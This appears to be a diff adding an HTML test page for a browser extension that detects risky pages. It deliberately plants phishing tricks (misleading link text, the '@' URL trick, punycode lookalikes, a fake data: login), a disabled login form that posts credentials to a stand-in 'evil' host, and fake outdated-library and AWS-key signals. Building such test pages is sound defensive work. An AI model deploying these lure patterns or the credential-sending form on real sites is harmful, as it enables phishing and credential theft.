@@ -1,0 +1,76 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Site Health Check: Test Page</title>
+  <style>
+    :root { --bg: #fafafa; --text: #1f2328; --muted: #59636e; --card: #fff; --border: #d1d9e0; color-scheme: light dark; }
+    @media (prefers-color-scheme: dark) { :root { --bg: #0d1117; --text: #e6edf3; --muted: #9198a1; --card: #161b22; --border: #30363d; } }
+    body { margin: 0; background: var(--bg); color: var(--text); font: 15px/1.6 system-ui, sans-serif; }
+    main { max-width: 720px; margin: 0 auto; padding: 32px 16px 64px; }
+    section { background: var(--card); border: 1px solid var(--border); border-radius: 10px; padding: 16px 20px; margin: 16px 0; }
+    h1 { margin-bottom: 4px; } h2 { font-size: 17px; margin: 0 0 8px; }
+    p.lead, small { color: var(--muted); }
+    ul { padding-left: 20px; } li { margin: 4px 0; }
+    input { font: inherit; padding: 6px 8px; margin: 4px 0; }
+  </style>
+</head>
+<body>
+<main>
+  <h1>Site Health Check test page</h1>
+  <p class="lead">This page has every issue the extension looks for, on purpose. Serve it over <code>http://localhost</code>, open the popup, and hover over the links.</p>
+
+  <section>
+    <h2>Risky links (hover over these)</h2>
+    <ul>
+      <li>Text/URL mismatch: <a href="https://paypal-account-verify.example.net/login">paypal.com</a></li>
+      <li>The "@" trick: <a href="https://www.google.com@evil.example.net/">Google sign-in</a></li>
+      <li>Punycode lookalike: <a href="https://xn--80ak6aa92e.com/">Apple ID</a></li>
+      <li>URL shortener: <a href="https://bit.ly/3example">Track your package</a></li>
+      <li>data: URL: <a href="data:text/html,<h1>Fake login</h1>">Open document</a></li>
+      <li>Raw IP address: <a href="http://203.0.113.42/admin">Admin panel</a></li>
+      <li>javascript: link (info only): <a href="javascript:void(0)">Toggle menu</a></li>
+      <li>Safe link (no tooltip): <a href="https://developer.mozilla.org/">MDN Web Docs</a></li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>Login form that sends credentials to another site</h2>
+    <form action="https://collect.evil.example.net/steal" method="post" onsubmit="return false">
+      <input name="user" placeholder="Email" autocomplete="off"><br>
+      <input type="password" name="pass" placeholder="Password" autocomplete="off"><br>
+      <button type="submit">Sign in (does nothing)</button>
+    </form>
+    <small>Click the password box: a warning bubble should appear before you type. The popup also reports "Password field on an unencrypted page" (critical), because this page is served over HTTP.</small>
+  </section>
+
+  <section>
+    <h2>Block mode (click these)</h2>
+    <p>These use the reserved <code>.invalid</code> domain ending, so they never load a real site. Each should open the extension's full-page warning instead.</p>
+    <ul>
+      <li>Real domain hidden after a trusted one: <a href="https://paypal.com.secure-login.invalid/">PayPal sign-in</a></li>
+      <li>Cyrillic letters that look like "apple": <a href="https://xn--80ak6aa92e.invalid/">Apple ID</a></li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>Page code</h2>
+    <ul>
+      <li>Pretends to load an old <strong>jQuery 1.12.4</strong> (known XSS CVEs)</li>
+      <li>Has a fake <strong>AWS access key</strong> in an inline script (AWS's official documentation example)</li>
+      <li>References a <strong>CDN script without an integrity hash</strong> (marked <code>type="text/plain"</code> so it never runs)</li>
+    </ul>
+  </section>
+
+</main>
+
+<script type="text/plain" src="https://cdn.jsdelivr.net/npm/example-widget@1.0.0/widget.min.js"></script>
+<script>
+  // Simulates an outdated jQuery without loading one.
+  window.jQuery = { fn: { jquery: '1.12.4' } };
+  // AWS's documented example key: not a real credential.
+  const AWS_ACCESS_KEY_ID = 'AKIAIOSFODNN7EXAMPLE';
+</script>
+</body>
+</html>
